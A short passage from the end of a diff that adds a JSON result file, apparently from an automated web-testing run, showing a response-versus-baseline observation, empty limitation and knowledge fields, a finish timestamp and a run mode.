+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    }
+   ]
+  }
+ ],
+ "finished_at": "2026-12-14T22:15:49+0700",
+ "mode": "moi_dau_vao"
+}
